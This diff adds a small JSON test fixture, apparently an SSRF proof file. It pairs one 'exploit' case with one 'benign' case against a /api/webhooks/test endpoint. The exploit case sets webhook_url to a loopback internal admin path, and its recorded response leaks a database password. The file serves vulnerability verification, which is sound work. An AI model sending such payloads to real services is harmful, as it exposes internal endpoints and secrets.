@@ -1,0 +1,43 @@
+{
+  "format": "murk.seal.prove/v1",
+  "cases": [
+    {
+      "id": "exploit-loopback",
+      "kind": "exploit",
+      "request": {
+        "method": "POST",
+        "path": "/api/webhooks/test",
+        "body": "{\"webhook_url\":\"http://127.0.0.1:18802/internal/admin\"}",
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "response": {
+        "status": 200,
+        "headers": {
+          "Content-Type": "application/json"
+        },
+        "body": "{\"fetched\":\"http://127.0.0.1:18802/internal/admin\",\"body\":\"{\\\"db_password\\\":\\\"hunter2\\\"}\"}"
+      }
+    },
+    {
+      "id": "benign-public",
+      "kind": "benign",
+      "request": {
+        "method": "POST",
+        "path": "/api/webhooks/test",
+        "body": "{\"webhook_url\":\"https://hooks.example.com/x\"}",
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "response": {
+        "status": 200,
+        "headers": {
+          "Content-Type": "application/json"
+        },
+        "body": "{\"queued\":\"https://hooks.example.com/x\"}"
+      }
+    }
+  ]
+}
